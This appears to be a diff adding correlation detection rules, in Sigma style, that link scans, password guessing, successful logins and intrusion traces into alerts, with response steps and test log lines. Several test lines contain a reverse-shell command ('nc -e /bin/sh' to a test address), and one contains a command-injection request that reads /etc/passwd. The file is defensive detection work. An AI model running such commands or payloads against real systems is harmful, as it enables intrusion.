@@ -1,0 +1,168 @@
+title: Reconnaissance of any kind
+id: base-chain-recon
+name: chain_recon
+level: informational
+correlation:
+  type: event_count
+  rules: [network-port-scan, web-enumeration, web-secret-search, network-sweep]
+  group-by: [source.ip]
+  timespan: 1h
+  condition: {gte: 1}
+  generate: true
+---
+title: Attack on logins of any kind
+id: base-chain-logins
+name: chain_logins
+level: informational
+correlation:
+  type: event_count
+  rules: [ssh-brute-force, login-spraying, login-brute-force, web-login-brute-force]
+  group-by: [source.ip]
+  timespan: 1h
+  condition: {gte: 1}
+  generate: true
+---
+title: Scan followed by an attack on logins
+id: chain-scan-logins
+status: stable
+description: The same address first looked around and then tried passwords.
+tags: [attack.reconnaissance, attack.credential_access, attack.t1595, attack.t1110]
+level: high
+correlation:
+  type: temporal_ordered
+  rules: [chain_recon, chain_logins]
+  group-by: [source.ip]
+  timespan: 6h
+  generate: true
+tameng:
+  confidence: 0.9
+  response: [Block the address., Check all logins of the last hours.]
+  tests:
+    - name: ports, then passwords
+      fires: true
+      lines:
+        - '@25 Dec  1 08:00:00 web-1 kernel: [  123.456789] [UFW BLOCK] IN=eth0 OUT= MAC=00 SRC=203.0.113.9 DST=198.51.100.5 LEN=44 TTL=242 PROTO=TCP SPT=40000 DPT={n} WINDOW=1024 SYN'
+        - '@12 Dec  1 08:00:00 web-1 sshd[{n}]: Failed password for root from 203.0.113.9 port 4{n} ssh2'
+    - name: two addresses
+      fires: false
+      lines:
+        - '@25 Dec  1 08:00:00 web-1 kernel: [  123.456789] [UFW BLOCK] IN=eth0 OUT= MAC=00 SRC=203.0.113.8 DST=198.51.100.5 LEN=44 TTL=242 PROTO=TCP SPT=40000 DPT={n} WINDOW=1024 SYN'
+        - '@12 Dec  1 08:00:00 web-1 sshd[{n}]: Failed password for root from 203.0.113.9 port 4{n} ssh2'
+---
+title: Break-in from the first scan to the login
+id: chain-break-in
+status: stable
+description: The same address scanned, tried passwords and then logged in.
+tags: [attack.reconnaissance, attack.credential_access, attack.initial_access, attack.t1595, attack.t1110, attack.t1078]
+level: critical
+correlation:
+  type: temporal_ordered
+  rules: [chain-scan-logins, login_succeeded]
+  group-by: [source.ip]
+  timespan: 6h
+  generate: true
+tameng:
+  confidence: 0.95
+  response:
+    - Treat the account and the machine as taken over.
+    - End the sessions, change the password and isolate the machine.
+    - Look at everything that happened on the machine since the login.
+  tests:
+    - name: the whole way
+      fires: true
+      lines:
+        - '@25 Dec  1 08:00:00 web-1 kernel: [  123.456789] [UFW BLOCK] IN=eth0 OUT= MAC=00 SRC=203.0.113.9 DST=198.51.100.5 LEN=44 TTL=242 PROTO=TCP SPT=40000 DPT={n} WINDOW=1024 SYN'
+        - '@12 Dec  1 08:00:00 web-1 sshd[{n}]: Failed password for root from 203.0.113.9 port 4{n} ssh2'
+        - 'Dec  1 08:02:00 web-1 sshd[99]: Accepted password for root from 203.0.113.9 port 499 ssh2'
+    - name: without a scan
+      fires: false
+      lines:
+        - '@12 Dec  1 08:00:00 web-1 sshd[{n}]: Failed password for root from 203.0.113.9 port 4{n} ssh2'
+        - 'Dec  1 08:02:00 web-1 sshd[99]: Accepted password for root from 203.0.113.9 port 499 ssh2'
+---
+title: Login after which something was changed as root
+id: base-chain-root
+name: chain_root
+level: informational
+detection:
+  sudo: {event.action: [privileged-command, privilege-escalation], event.outcome: success}
+  special: {event.action: special-privileges}
+  condition: 1 of them
+---
+title: Traces of an intruder on a machine
+id: base-chain-host
+name: chain_host
+level: informational
+correlation:
+  type: event_count
+  rules: [linux-reverse-shell, linux-download-and-run, linux-privilege-search, linux-discovery-burst, attack-tool-started, linux-service-spawns-shell, linux-credential-files, linux-uid-zero, linux-logs-tampered, linux-persistence-file, windows-lsass, windows-service-installed, windows-log-cleared, crypto-miner]
+  group-by: [host.name]
+  timespan: 1h
+  condition: {gte: 1}
+  generate: true
+---
+title: Guessed login on a machine
+id: base-chain-guessed
+name: chain_guessed
+level: informational
+correlation:
+  type: event_count
+  rules: [login-guessed, login-spraying-success, chain-break-in]
+  group-by: [host.name]
+  timespan: 1h
+  condition: {gte: 1}
+  generate: true
+---
+title: Break-in followed by traces on the machine
+id: chain-break-in-host
+status: stable
+description: After a guessed login, the machine shows what intruders do next.
+tags: [attack.initial_access, attack.execution, attack.credential_access, attack.persistence, attack.t1078, attack.t1059, attack.t1110]
+level: critical
+correlation:
+  type: temporal_ordered
+  rules: [chain_guessed, chain_host]
+  group-by: [host.name]
+  timespan: 1d
+  generate: true
+tameng:
+  confidence: 0.95
+  response: [Isolate the machine now., Keep its memory and disks., 'Change every password and key that was on it.', Build it again from a clean image.]
+  tests:
+    - name: login and reverse shell
+      fires: true
+      lines:
+        - '@12 Dec  1 08:00:00 web-1 sshd[{n}]: Failed password for root from 203.0.113.9 port 4{n} ssh2'
+        - 'Dec  1 08:02:00 web-1 sshd[99]: Accepted password for root from 203.0.113.9 port 499 ssh2'
+        - 'Dec  1 08:03:00 web-1 CRON[7]: (root) CMD (nc -e /bin/sh 203.0.113.9 4444)'
+    - name: another machine
+      fires: false
+      lines:
+        - '@12 Dec  1 08:00:00 web-1 sshd[{n}]: Failed password for root from 203.0.113.9 port 4{n} ssh2'
+        - 'Dec  1 08:02:00 web-1 sshd[99]: Accepted password for root from 203.0.113.9 port 499 ssh2'
+        - 'Dec  1 08:03:00 db-1 CRON[7]: (root) CMD (nc -e /bin/sh 203.0.113.9 4444)'
+---
+title: Attack on a website followed by traces on the server
+id: chain-web-to-host
+description: A machine that serves a website was attacked over HTTP, and shortly after it shows what intruders do.
+tags: [attack.initial_access, attack.execution, attack.t1190, attack.t1059]
+falsepositives: [Attacks happen all the time. Look whether the trace on the machine is real.]
+level: critical
+correlation:
+  type: temporal_ordered
+  rules: [web_attack, chain_host]
+  group-by: [host.name]
+  timespan: 30m
+  generate: true
+tameng:
+  confidence: 0.75
+  response: [Compare the time of the request with the start of the process., Isolate the machine., Close the hole before you start the application again.]
+  tests:
+    - name: command injection and a shell
+      fires: true
+      lines:
+        - 'Dec  1 08:00:00 web-1 nginx: 203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /ping?host=127.0.0.1;cat%20/etc/passwd HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+        - 'Dec  1 08:03:00 web-1 CRON[7]: (www-data) CMD (nc -e /bin/sh 203.0.113.9 4444)'
+    - name: only the request
+      fires: false
+      lines: ['Dec  1 08:00:00 web-1 nginx: 203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /ping?host=127.0.0.1;cat%20/etc/passwd HTTP/1.1" 200 512 "-" "Mozilla/5.0"']
